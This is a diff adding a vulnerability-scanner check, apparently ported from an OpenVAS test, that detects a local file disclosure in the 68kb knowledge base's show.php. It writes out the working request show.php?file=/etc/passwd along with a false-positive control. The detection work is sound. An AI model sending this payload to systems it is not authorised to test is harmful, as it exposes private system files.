@@ -1,0 +1,117 @@
+# 68designs 68kb themes/admin/default/modules/show.php file parameter file disclosure (no CVE)
+#
+# show.php returns the file named in its file parameter, so show.php?file=/etc/passwd shows /etc/passwd.
+#
+# Detection (QoD 75): show.php must answer 200, and the request with file=/etc/passwd must return a passwd entry.
+# Control: the same request for a file that cannot exist must not, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_68k_39845.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control and a read-only proof (no remote file is included).
+uid: 9b94d0b9-c206-44cd-9e6f-bdbd825858cc
+name: "68kb show.php file parameter local file disclosure"
+description: |
+  The show.php script of the 68designs 68kb knowledge base theme returns the content of the file named in its file
+  parameter without sanitising it, which lets anyone read local files.
+
+  This check requests themes/admin/default/modules/show.php under /68k, /cms and the web root, then sets file to
+  /etc/passwd and reports the application when the reply holds a passwd entry. The same request for a file that
+  cannot exist must not return one, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [68kb, 68designs, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/68k", "/cms", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/themes/admin/default/modules/show.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200"
+    path: "{{dir}}/themes/admin/default/modules/show.php?file=/etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: page.status == 200 && r.status == 200 && ereg("root:.*:0:[01]:", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/themes/admin/default/modules/show.php?file=/etc/{{g.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "68kb show.php file parameter local file disclosure"
+        description: "The file parameter of themes/admin/default/modules/show.php with /etc/passwd returned a passwd entry, while the same request for a file that does not exist did not."
+        remediation: "Update 68kb, or block direct access to the themes/ directory of the application."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/themes/admin/default/modules/show.php?file=/etc/passwd included the file"
+      stop: true
